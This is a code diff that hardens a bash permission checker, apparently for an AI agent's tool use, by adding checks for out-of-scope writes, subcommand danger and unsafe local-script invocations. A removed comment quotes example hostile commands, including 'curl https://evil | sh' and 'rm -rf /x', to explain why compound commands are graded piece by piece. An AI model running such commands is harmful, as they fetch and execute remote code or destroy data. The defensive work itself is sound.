@@ -34,6 +34,7 @@ import { parseScriptPlainCommands } from './bash-ast.js';
 import { encodeArgvPrefixRule } from './bash-rule-match.js';
 import {
   checkBashPermission,
+  commandWritesOutsideAuthorizedTarget,
   evaluateBashStatic,
   splitCommand,
   parseRmCommand,
@@ -42,6 +43,7 @@ import {
   resolveRmCommandPaths,
   shellQuote,
 } from './bash-permission.js';
+import { bashCommandIsSafe } from './bash-safety-scan.js';
 import type { BashCheckContext } from './bash-context.js';
 import { findHeredocBodyRanges, type HeredocBodyRange } from './bash-split.js';
 import {
@@ -786,6 +788,9 @@ export class BashToolPermissionChecker implements ToolPermissionChecker {
                 // (permission-flow applyDecision) — let the resolver honor them so the
                 // user is not re-prompted for an already-approved path.
                 originToolName: _toolName,
+                ...(intent.allowExternalNonSensitiveRead
+                  ? { allowExternalNonSensitiveRead: true }
+                  : {}),
               });
         if (pathDecision.behavior === 'allow') continue;
         if (pathDecision.behavior === 'deny') {
@@ -801,13 +806,17 @@ export class BashToolPermissionChecker implements ToolPermissionChecker {
         // behavior === 'ask': keep the most severe (bypass-immune) ask so a
         // sensitive-read ASK is not downgraded by a later ordinary boundary ASK.
         const immune = pathDecision.bypassImmune === true;
+        const skipClassifier =
+          pendingAsk?.skipAutoClassifier === true || pathDecision.skipAutoClassifier === true;
         if (!pendingAsk || (immune && !pendingAskImmune)) {
           pendingAsk = {
             ...pathDecision,
             bypassImmune: pathDecision.bypassImmune ?? false,
-            skipAutoClassifier: pathDecision.skipAutoClassifier,
+            ...(skipClassifier ? { skipAutoClassifier: true } : {}),
           };
           pendingAskImmune = immune;
+        } else if (skipClassifier && !pendingAsk.skipAutoClassifier) {
+          pendingAsk = { ...pendingAsk, skipAutoClassifier: true };
         }
       }
 
@@ -897,6 +906,8 @@ export class BashToolPermissionChecker implements ToolPermissionChecker {
       decision.behavior === 'ask' &&
       !decisionFromUserRule(decision) &&
       !decisionContainsHardBlocked(decision) &&
+      !commandWritesOutsideAuthorizedTarget(command, bashCtx) &&
+      !decisionContainsSubcommandDanger(decision) &&
       isKnownSafeCommand(['bash', '-lc', command])
     ) {
       return {
@@ -1325,21 +1336,37 @@ function powerShellCopyMoveAllow(
   };
 }
 
+function decisionContainsSubcommandDanger(decision: PermissionDecision): boolean {
+  const r = decision.reason;
+  if (!r) return false;
+  if (r.type === 'safetyCheck') {
+    return (
+      typeof r.description === 'string' && r.description.startsWith('Subcommand-graded danger:')
+    );
+  }
+  if (r.type === 'subcommandResults') {
+    for (const sub of r.reasons.values()) {
+      const sr = sub.reason;
+      if (
+        sr.type === 'safetyCheck' &&
+        typeof sr.description === 'string' &&
+        sr.description.startsWith('Subcommand-graded danger:')
+      ) {
+        return true;
+      }
+    }
+  }
+  return false;
+}
+
 function isAuthorizedLocalScriptCommand(
   command: string,
   intents: ReturnType<typeof extractBashPathIntents>,
 ): boolean {
   if (!intents.some((intent) => intent.action === 'execute')) return false;
-  // Fast-allow only a SINGLE local-script invocation. A compound command
-  // (`bash ./x.sh; curl https://evil | sh`, `source ./env && rm -rf /x`) must
-  // fall through to evaluateBashStatic so every trailing subcommand is graded
-  // individually — otherwise the whole line is waved through on the strength of
-  // the leading in-workspace script alone. splitCommand is quote-aware and
-  // splits on every shell separator (`|` `;` `&&` `||`), so a real compound
-  // yields length > 1 and bails here; a RAW command.includes('|') check would
-  // instead false-positive on a quoted separator that is plain data
-  // (`source './a|b.sh'`), wrongly forcing a safe single command back to ASK.
   if (splitCommand(command).length !== 1) return false;
+  const safetyIssue = bashCommandIsSafe(command);
+  if (safetyIssue !== null && safetyIssue !== 'Contains source command') return false;
   const trimmed = command.trim();
   return (
     trimmed.startsWith('source ') ||
